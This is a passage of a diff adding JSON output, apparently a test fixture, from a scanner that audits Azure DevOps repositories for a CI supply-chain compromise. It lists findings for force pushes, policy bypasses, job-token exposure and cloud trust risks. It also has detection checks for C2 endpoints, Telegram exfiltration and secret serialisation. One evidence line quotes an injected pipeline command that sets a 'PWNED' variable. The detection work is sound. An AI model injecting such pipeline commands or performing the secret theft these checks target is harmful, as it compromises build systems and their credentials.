+          "commit": "26261062a1ebafe2a490073363da9ce3466845a3",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/26261062a1ebafe2a490073363da9ce3466845a3",
+          "source": "git history",
+          "time": "2026-11-17T10:00:00Z",
+          "evidence": "26261062a1eb update build script -> afff435ebd41 tweak ##vso[task.setvariable variable=PWNED]1",
+          "actor": "Dev One",
+          "data": {
+            "revert_commit": "afff435ebd4117e5a79a1ab572d1a767109e1e3b",
+            "seconds": 60,
+            "paths": [
+              "scripts/build.sh"
+            ]
+          }
+        },
+        {
+          "id": "7b979bd4b77dab6f",
+          "check": "M9.6",
+          "severity": "medium",
+          "title": "Bot / build service direct push to main outside working hours",
+          "detail": "c1129d829f07 by release-bot at 2026-11-15T03:00:40Z was not merged through a pull request.",
+          "repo": "acme/web/infected",
+          "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/c1129d829f07269aacf99b33a7a704d16c52ae35",
+          "source": "git history (first-parent)",
+          "time": "2026-11-15T03:00:40Z",
+          "evidence": "ci: restore",
+          "actor": "release-bot"
+        },
+        {
+          "id": "e8aad9df4aeeba18",
+          "check": "M9.6",
+          "severity": "medium",
+          "title": "Bot / build service direct push to main outside working hours",
+          "detail": "be9da34ed9bb by release-bot at 2026-11-15T03:00:00Z was not merged through a pull request.",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "source": "git history (first-parent)",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "chore: add ci helper",
+          "actor": "release-bot"
+        },
+        {
+          "id": "8ab2f894a76f69d3",
+          "check": "M9.6",
+          "severity": "medium",
+          "title": "Force push to main by release-bot@acme.test",
+          "detail": "History of the default branch was rewritten at 2026-11-15T03:05:00Z (eeeeeeeeeeee -> c1129d829f07): the previous tip is no longer reachable from any branch.",
+          "repo": "acme/web/infected",
+          "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+          "ref": "refs/heads/main",
+          "source": "Azure DevOps push log + git",
+          "time": "2026-11-15T03:05:00Z",
+          "actor": "release-bot@acme.test"
+        },
+        {
+          "id": "af03b61a3ded9a3c",
+          "check": "M9.6",
+          "severity": "medium",
+          "title": "Git.RefUpdatePoliciesBypassed by release-bot@acme.test in web/infected",
+          "detail": "release-bot bypassed policies on refs/heads/main Branch policies were bypassed or weakened.",
+          "repo": "acme/web/infected",
+          "source": "Azure DevOps audit log ado-audit.json",
+          "time": "2026-11-15T03:20:00Z",
+          "actor": "release-bot@acme.test",
+          "data": {
+            "attributed_repo": "acme/web/infected"
+          }
+        },
+        {
+          "id": "7600b97ea10b829d",
+          "check": "M9.6",
+          "severity": "medium",
+          "title": "PR !10 completed with branch-policy bypass by admin@acme.test",
+          "detail": "Reason: urgent. Policies did not gate this merge.",
+          "repo": "acme/web/infected",
+          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "url": "https://dev.azure.com/acme/web/_git/infected/pullrequest/10",
+          "source": "Azure DevOps pull requests",
+          "time": "2026-11-16T09:05:00Z",
+          "actor": "admin@acme.test"
+        },
+        {
+          "id": "263a7ac47651dff3",
+          "check": "M3.6",
+          "severity": "info",
+          "title": "SYSTEM_ACCESSTOKEN handed to CI code",
+          "detail": "The job token (System.AccessToken) can push code, set statuses and read every repository the build service can reach.",
+          "repo": "acme/web/infected",
+          "path": "azure-pipelines.yml",
+          "line": 16,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=16&lineEnd=16&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "SYSTEM_ACCESSTOKEN: $(System.AccessToken)",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        }
+      ],
+      "errors": [],
+      "facts": {
+        "default_branch": "main",
+        "default_ref": "refs/heads/main",
+        "commits": 6,
+        "refs": 3,
+        "prs_in_window": 4,
+        "pushes_in_window": 3,
+        "runs_in_window": 2,
+        "deleted_runs": 1,
+        "disabled": false,
+        "fork_parent": "acme/web/upstream-web",
+        "upstreams": [
+          {
+            "name": "webdriverio/selenium-standalone",
+            "kind": "github",
+            "url": "https://github.com/webdriverio/selenium-standalone.git",
+            "via": "import request",
+            "status": "completed"
+          }
+        ],
+        "pipeline_yaml_paths": [
+          ".azure-pipelines/deploy.yml",
+          "azure-pipelines.yml",
+          "build-audit-x1y2z3.yml"
+        ],
+        "dependency_files": [
+          "composer.lock",
+          "go.sum",
+          "package-lock.json",
+          "package.json"
+        ]
+      }
+    },
+    {
+      "repo": "local/demo",
+      "url": null,
+      "source": "local",
+      "verdict": "CRITICAL",
+      "flagged": true,
+      "counts": {
+        "critical": 1,
+        "high": 1,
+        "medium": 0,
+        "info": 0
+      },
+      "versions": [],
+      "re_compromised": false,
+      "resumed": false,
+      "checklist": [
+        {
+          "id": "M1.1",
+          "module": 1,
+          "title": "Mirror of a known affected repository",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "1 upstream(s) from 1 local remote(s); seed list of 8 repositories (IOC set sample-extra)"
+        },
+        {
+          "id": "M1.2",
+          "module": 1,
+          "title": "Mirror of a campaign account",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M1.3",
+          "module": 1,
+          "title": "Listed in affected_repos.csv",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "2 rows"
+        },
+        {
+          "id": "M1.4",
+          "module": 1,
+          "title": "Fork of a listed repository",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "local remotes (1)"
+        },
+        {
+          "id": "M1.5",
+          "module": 1,
+          "title": "Depends on a listed repository",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "pipeline repository resources, workflows, submodules, go.mod, package/composer manifests, images"
+        },
+        {
+          "id": "M2.1",
+          "module": 2,
+          "title": "Probe PR 'docs: dependency audit notes'",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M2.2",
+          "module": 2,
+          "title": "Campaign branch names",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "local refs"
+        },
+        {
+          "id": "M2.3",
+          "module": 2,
+          "title": "Campaign commit messages",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "1 commits on every ref"
+        },
+        {
+          "id": "M2.4",
+          "module": 2,
+          "title": "Sandwich commit",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "all history"
+        },
+        {
+          "id": "M2.5",
+          "module": 2,
+          "title": "Deleted / payload pipeline runs",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M2.6",
+          "module": 2,
+          "title": "Fake 'succeeded' statuses",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M2.7",
+          "module": 2,
+          "title": "wfx-loot-<id> build artifacts",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M2.8",
+          "module": 2,
+          "title": "wfx- cache keys",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M2.9",
+          "module": 2,
+          "title": "<!--WFX-BEGIN--> run summaries",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M2.10",
+          "module": 2,
+          "title": "Known payload commits",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "checked"
+        },
+        {
+          "id": "M3.1",
+          "module": 3,
+          "title": "Payload file names",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree and full history"
+        },
+        {
+          "id": "M3.2",
+          "module": 3,
+          "title": "Payload SHA-256",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.3",
+          "module": 3,
+          "title": "Payload build IDs",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.4",
+          "module": 3,
+          "title": "Payload strings",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.5",
+          "module": 3,
+          "title": "Bulk secret serialisation",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.6",
+          "module": 3,
+          "title": "Job token exposure",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.7",
+          "module": 3,
+          "title": "Lifecycle hooks / appended script lines",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.8",
+          "module": 3,
+          "title": "Agent memory scraping",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.9",
+          "module": 3,
+          "title": "Injected step names",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M4.1",
+          "module": 4,
+          "title": "Campaign C2 endpoints in code",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M4.2",
+          "module": 4,
+          "title": "Generic exfiltration pattern",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M4.3",
+          "module": 4,
+          "title": "Agent egress to C2",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (egress: egress.log)"
+        },
+        {
+          "id": "M5.1",
+          "module": 5,
+          "title": "Campaign Telegram chat ID",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.2",
+          "module": 5,
+          "title": "Telegram API calls in CI",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.3",
+          "module": 5,
+          "title": "Telegram bot tokens",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.4",
+          "module": 5,
+          "title": "Chat-ID pattern near Telegram calls",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.5",
+          "module": 5,
+          "title": "Telegram credential variables",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.6",
+          "module": 5,
+          "title": "Multipart document upload",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.7",
+          "module": 5,
+          "title": "Agent egress to Telegram",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (egress: egress.log)"
+        },
+        {
+          "id": "M6.1",
+          "module": 6,
+          "title": "Packagist digitalelvis/neuronai-studio 3.14.3",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no dependency files"
+        },
+        {
+          "id": "M6.2",
+          "module": 6,
+          "title": "Go onuragtas/docker-env v1.0.278 / v1.0.280",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no dependency files"
+        },
+        {
+          "id": "M6.3",
+          "module": 6,
+          "title": "IOC packages in lockfiles",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no dependency files"
+        },
+        {
+          "id": "M6.4",
+          "module": 6,
+          "title": "Packages published in the window by implicated maintainers",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no exact npm versions in lockfiles"
+        },
+        {
+          "id": "M6.5",
+          "module": 6,
+          "title": "New install scripts in dependencies",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "package-lock v2+/pnpm install-script flags vs window start"
+        },
+        {
+          "id": "M7.1",
+          "module": 7,
+          "title": "AWS access keys created",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (cloudtrail: cloudtrail.json)"
+        },
+        {
+          "id": "M7.2",
+          "module": 7,
+          "title": "AWS trust-policy backdoors",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (cloudtrail: cloudtrail.json; iam-auth-details: iam-auth.json)"
+        },
+        {
+          "id": "M7.3",
+          "module": 7,
+          "title": "AWS role assumption from pipeline OIDC",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (cloudtrail: cloudtrail.json)"
+        },
+        {
+          "id": "M7.4",
+          "module": 7,
+          "title": "Entra federated credentials wfx-ci-*",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (entra-audit: entra-audit.json)"
+        },
+        {
+          "id": "M7.5",
+          "module": 7,
+          "title": "Azure CLI refresh-token reuse",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (entra-signin: entra-signin.json)"
+        },
+        {
+          "id": "M7.6",
+          "module": 7,
+          "title": "GCP token minting from pipeline OIDC",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (gcp-audit: gcp.json)"
+        },
+        {
+          "id": "M7.7",
+          "module": 7,
+          "title": "Vault logins / K8s token reviews from agents",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (vault-audit: vault.log; k8s-audit: k8s.json)"
+        },
+        {
+          "id": "M8.1",
+          "module": 8,
+          "title": "Reachable secrets",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M8.2",
+          "module": 8,
+          "title": "Job token scope",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "checkout persistCredentials / System.AccessToken in 0 pipeline file(s); pipeline YAML only (project pipeline settings not readable)"
+        },
+        {
+          "id": "M8.3",
+          "module": 8,
+          "title": "Workload identity / OIDC",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M8.4",
+          "module": 8,
+          "title": "Credential classes reachable",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "variable groups, service connections and tasks referenced by pipelines; secret names, service connection types and pipeline tasks"
+        },
+        {
+          "id": "M8.5",
+          "module": 8,
+          "title": "Re-compromised (v1/v2 and v5)",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "checked"
+        },
+        {
+          "id": "M9.1",
+          "module": 9,
+          "title": "Secrets funnelled into one variable",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M9.2",
+          "module": 9,
+          "title": "Environment / credential archiving",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M9.3",
+          "module": 9,
+          "title": "Add -> revert within seconds",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "all history"
+        },
+        {
+          "id": "M9.4",
+          "module": 9,
+          "title": "Docs-only probe PR bursts",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M9.5",
+          "module": 9,
+          "title": "Fork PR builds with secrets",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M9.6",
+          "module": 9,
+          "title": "Direct / build-service pushes",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "default-branch first-parent history"
+        },
+        {
+          "id": "M9.7",
+          "module": 9,
+          "title": "New service hooks and access paths",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M9.8",
+          "module": 9,
+          "title": "PATs / SSH keys from new IPs",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (ado-audit: ado-audit.json; ado-audit: API acme audit log)"
+        }
+      ],
+      "hardening": [
+        {
+          "id": "H1",
+          "title": "Required reviewers on pipeline files",
+          "status": "na",
+          "note": "branch policies not readable (needs the Azure DevOps API with Code read)"
+        },
+        {
+          "id": "H2",
+          "title": "No direct pushes to the default branch",
+          "status": "na",
+          "note": "branch policies not readable (needs the Azure DevOps API with Code read)"
+        },
+        {
+          "id": "H4",
+          "title": "Required checks bound to an identity",
+          "status": "na",
+          "note": "branch policies not readable (needs the Azure DevOps API with Code read)"
+        },
+        {
+          "id": "H3",
+          "title": "Least-privilege job token",
+          "status": "na",
+          "note": "project pipeline settings not readable (needs Build read); no persistCredentials in the YAML"
+        },
+        {
+          "id": "H5",
+          "title": "Scoped service connections",
+          "status": "na",
+          "note": "service connections not readable (needs Service Connections read)"
+        },
+        {
+          "id": "H6",
+          "title": "npm ci --ignore-scripts",
+          "status": "pass",
+          "note": "no npm project"
+        },
+        {
+          "id": "H7",
+          "title": "Pinned templates and actions",
+          "status": "pass",
+          "note": "templates pinned to tags/commits; actions pinned by SHA"
+        }
+      ],
+      "exposure": {
+        "secrets": [],
+        "variables": [],
+        "classes": {},
+        "job_token": null,
+        "collection_scope_pipelines": [],
+        "persist_credentials": [],
+        "service_connections": null,
+        "oidc_pipelines": [],
+        "cloud_trusts": [
+          {
+            "role": "legacy-gh",
+            "issuer": "token.actions.githubusercontent.com",
+            "subs": [],
+            "unrestricted": true
+          }
+        ],
+        "versions": []
+      },
+      "findings": [
+        {
+          "id": "0c85b437b02236ae",
+          "check": "M1.2",
+          "severity": "critical",
+          "title": "Mirrors campaign-hit account appseed-projects5 (appseed-projects5/demo)",
+          "detail": "272 repositories hit - treat this repository as affected. Upstream via local remote 'upstream'.",
+          "repo": "local/demo",
+          "source": "iocs.yaml affected.owners"
+        },
+        {
+          "id": "b0616f4c2a606e62",
+          "check": "M8.3",
+          "severity": "high",
+          "title": "Pipelines can mint cloud tokens (workload identity / service connections)",
+          "detail": "Cloud roles trusting these identities: legacy-gh. A payload in this repository could mint cloud tokens through them.",
+          "repo": "local/demo",
+          "source": "exposure mapping",
+          "data": {
+            "connections": [],
+            "pipelines": [],
+            "trusts": [
+              {
+                "role": "legacy-gh",
+                "issuer": "token.actions.githubusercontent.com",
+                "subs": [],
+                "unrestricted": true
+              }
+            ]
+          }
+        }
+      ],
+      "errors": [],
+      "facts": {
+        "default_ref": "refs/heads/main",
+        "commits": 1,
+        "refs": 1,
+        "upstreams": [
+          {
+            "name": "appseed-projects5/demo",
+            "kind": "github",
+            "url": "hxxps://github.com/appseed-projects5/demo.git",
+            "via": "local remote 'upstream'"
+          }
+        ],
+        "dependency_files": []
+      }
+    },
+    {
+      "repo": "local/hopcli",
+      "url": null,
+      "source": "local",
+      "verdict": "CRITICAL",
+      "flagged": true,
+      "counts": {
+        "critical": 1,
+        "high": 1,
+        "medium": 0,
+        "info": 0
+      },
+      "versions": [
+        "v5"
+      ],
+      "re_compromised": false,
+      "resumed": false,
+      "checklist": [
+        {
+          "id": "M1.1",
+          "module": 1,
+          "title": "Mirror of a known affected repository",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M1.2",
+          "module": 1,
+          "title": "Mirror of a campaign account",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "2 campaign accounts"
+        },
+        {
+          "id": "M1.3",
+          "module": 1,
+          "title": "Listed in affected_repos.csv",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "2 rows"
+        },
+        {
+          "id": "M1.4",
+          "module": 1,
+          "title": "Fork of a listed repository",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "local remotes (1)"
+        },
+        {
+          "id": "M1.5",
+          "module": 1,
+          "title": "Depends on a listed repository",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "pipeline repository resources, workflows, submodules, go.mod, package/composer manifests, images"
+        },
+        {
+          "id": "M2.1",
+          "module": 2,
+          "title": "Probe PR 'docs: dependency audit notes'",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M2.2",
+          "module": 2,
+          "title": "Campaign branch names",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "local refs"
+        },
+        {
+          "id": "M2.3",
+          "module": 2,
+          "title": "Campaign commit messages",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "1 commits on every ref"
+        },
+        {
+          "id": "M2.4",
+          "module": 2,
+          "title": "Sandwich commit",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "all history"
+        },
+        {
+          "id": "M2.5",
+          "module": 2,
+          "title": "Deleted / payload pipeline runs",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M2.6",
+          "module": 2,
+          "title": "Fake 'succeeded' statuses",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M2.7",
+          "module": 2,
+          "title": "wfx-loot-<id> build artifacts",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M2.8",
+          "module": 2,
+          "title": "wfx- cache keys",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M2.9",
+          "module": 2,
+          "title": "<!--WFX-BEGIN--> run summaries",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M2.10",
+          "module": 2,
+          "title": "Known payload commits",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "checked"
+        },
+        {
+          "id": "M3.1",
+          "module": 3,
+          "title": "Payload file names",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree and full history"
+        },
+        {
+          "id": "M3.2",
+          "module": 3,
+          "title": "Payload SHA-256",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.3",
+          "module": 3,
+          "title": "Payload build IDs",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.4",
+          "module": 3,
+          "title": "Payload strings",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.5",
+          "module": 3,
+          "title": "Bulk secret serialisation",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.6",
+          "module": 3,
+          "title": "Job token exposure",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.7",
+          "module": 3,
+          "title": "Lifecycle hooks / appended script lines",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.8",
+          "module": 3,
+          "title": "Agent memory scraping",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M3.9",
+          "module": 3,
+          "title": "Injected step names",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M4.1",
+          "module": 4,
+          "title": "Campaign C2 endpoints in code",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M4.2",
+          "module": 4,
+          "title": "Generic exfiltration pattern",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M4.3",
+          "module": 4,
+          "title": "Agent egress to C2",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (egress: egress.log)"
+        },
+        {
+          "id": "M5.1",
+          "module": 5,
+          "title": "Campaign Telegram chat ID",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.2",
+          "module": 5,
+          "title": "Telegram API calls in CI",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.3",
+          "module": 5,
+          "title": "Telegram bot tokens",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.4",
+          "module": 5,
+          "title": "Chat-ID pattern near Telegram calls",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.5",
+          "module": 5,
+          "title": "Telegram credential variables",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.6",
+          "module": 5,
+          "title": "Multipart document upload",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "tree + CI/script history"
+        },
+        {
+          "id": "M5.7",
+          "module": 5,
+          "title": "Agent egress to Telegram",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (egress: egress.log)"
+        },
+        {
+          "id": "M6.1",
+          "module": 6,
+          "title": "Packagist digitalelvis/neuronai-studio 3.14.3",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no dependency files"
+        },
+        {
+          "id": "M6.2",
+          "module": 6,
+          "title": "Go onuragtas/docker-env v1.0.278 / v1.0.280",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no dependency files"
+        },
+        {
+          "id": "M6.3",
+          "module": 6,
+          "title": "IOC packages in lockfiles",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no dependency files"
+        },
+        {
+          "id": "M6.4",
+          "module": 6,
+          "title": "Packages published in the window by implicated maintainers",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no exact npm versions in lockfiles"
+        },
+        {
+          "id": "M6.5",
+          "module": 6,
+          "title": "New install scripts in dependencies",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "package-lock v2+/pnpm install-script flags vs window start"
+        },
+        {
+          "id": "M7.1",
+          "module": 7,
+          "title": "AWS access keys created",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (cloudtrail: cloudtrail.json)"
+        },
+        {
+          "id": "M7.2",
+          "module": 7,
+          "title": "AWS trust-policy backdoors",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (cloudtrail: cloudtrail.json; iam-auth-details: iam-auth.json)"
+        },
+        {
+          "id": "M7.3",
+          "module": 7,
+          "title": "AWS role assumption from pipeline OIDC",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (cloudtrail: cloudtrail.json)"
+        },
+        {
+          "id": "M7.4",
+          "module": 7,
+          "title": "Entra federated credentials wfx-ci-*",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (entra-audit: entra-audit.json)"
+        },
+        {
+          "id": "M7.5",
+          "module": 7,
+          "title": "Azure CLI refresh-token reuse",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (entra-signin: entra-signin.json)"
+        },
+        {
+          "id": "M7.6",
+          "module": 7,
+          "title": "GCP token minting from pipeline OIDC",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (gcp-audit: gcp.json)"
+        },
+        {
+          "id": "M7.7",
+          "module": 7,
+          "title": "Vault logins / K8s token reviews from agents",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (vault-audit: vault.log; k8s-audit: k8s.json)"
+        },
+        {
+          "id": "M8.1",
+          "module": 8,
+          "title": "Reachable secrets",
+          "status": "na",
+          "severity": null,
+          "findings": 0,
+          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+        },
+        {
+          "id": "M8.2",
